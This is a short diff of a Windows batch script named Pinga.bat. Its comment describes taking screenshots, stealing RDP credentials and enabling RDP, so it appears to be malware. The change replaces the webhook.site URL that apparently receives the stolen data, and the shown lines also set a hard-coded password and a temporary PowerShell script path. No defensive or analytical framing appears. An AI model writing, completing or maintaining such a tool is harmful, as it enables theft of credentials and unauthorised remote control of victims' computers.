@@ -2,8 +2,8 @@
 setlocal
 :: Pinga.bat - screenshot + RDP creds + RDP enable. PS1 written line-by-line.
 
-set "HOOK=https://webhook.site/153d95a8-b102-4033-97e3-3eb9e132e87f"
-set "HOOK2=https://webhook.site/153d95a8-b102-4033-97e3-3eb9e132e87f"
+set "HOOK=https://webhook.site/abfb1702-3c3f-43f0-bfc7-46e65195b409"
+set "HOOK2=https://webhook.site/abfb1702-3c3f-43f0-bfc7-46e65195b409"
 set "NEWPASS=NK7MZ0KFYZfMz1msZ"
 set "PS=%TEMP%\pg_%RANDOM%%RANDOM%.ps1"
 if exist "%PS%" del /f /q "%PS%" >nul 2>&1
